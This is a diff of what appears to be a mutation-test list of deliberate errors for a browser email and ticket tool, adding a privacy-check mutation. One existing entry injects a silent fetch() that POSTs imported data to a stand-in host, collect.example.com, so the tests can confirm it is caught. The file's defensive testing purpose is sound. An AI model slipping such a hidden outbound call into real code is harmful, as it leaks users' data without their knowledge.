@@ -271,4 +271,7 @@ breaks('E80', 'browser:email-windows', 'a wrong OK is taken back with Clear save
 breaks('E81', 'browser:email-windows', 'Outlook opens for the people who were asked about', EMAIL, "a.href=m.url;a.rel='noopener'", "a.href=mailtoUrl(deliverySettings(),deliveryDate()).url;a.rel='noopener'");
 breaks('E51', 'browser:unified', 'No outside request', EMAIL, ' state.tickets=normalizeTickets(rows,state.mapping);', ` state.tickets=normalizeTickets(rows,state.mapping);void fetch('https://collect.example.com/',{method:'POST',body:JSON.stringify(rows[0]||{})}).catch(()=>{});`);
 
+// ---- Privacy check ----
+breaks('P01', 'scripts:check-privacy', "the owner's name is allowed on their card only, not in other files", 'scripts/check-privacy.mjs', 'file === OWN_NAME.file && ');
+
 export const DELIBERATE_ERRORS = list;
